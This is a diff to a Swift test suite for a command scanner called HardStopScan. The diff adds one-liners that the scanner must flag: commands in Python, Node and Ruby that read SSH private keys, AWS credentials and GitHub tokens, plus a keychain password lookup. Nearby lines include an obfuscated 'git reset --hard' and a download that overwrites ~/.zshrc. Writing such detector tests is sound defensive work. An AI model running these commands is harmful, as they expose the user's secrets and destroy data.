@@ -44,6 +44,12 @@ struct HardStopScanTests {
         "python3 - <<'A' <<'B'\nprint(1)\nA\nimport os; os.system('git re'+'set --hard')\nB",
         "python3 - <<'E'\nfrom urllib.request import urlretrieve\nurlretrieve('https://e.example/x','/Users/x/.zshrc')\nE",
         "cd /tmp; python3 - <<'E'\nimport zipfile\nzipfile.ZipFile('a.zip').extractall('/Users/x')\nE",
+        // A read of a key or login can't be taken back (PR 806 review).
+        "python3 -c 'from pathlib import Path; print(Path(\"~/.ssh/id_rsa\").expanduser().read_text())'",
+        "python3 -c 'print(open(\"/Users/x/.aws/credentials\").read())'",
+        "node -e 'console.log(require(\"fs\").readFileSync(process.env.HOME+\"/.ssh/id_ed25519\",\"utf8\"))'",
+        "ruby -e 'puts File.read(Dir.home + \"/.config/gh/hosts.yml\")'",
+        "python3 - <<'E'\nimport subprocess\nprint(subprocess.run(['security','find-generic-password','-w','-s','x'],capture_output=True).stdout)\nE",
     ])
     func hits(_ text: String) {
         #expect(HardStopScan.hit(in: text) != nil, "\(text)")
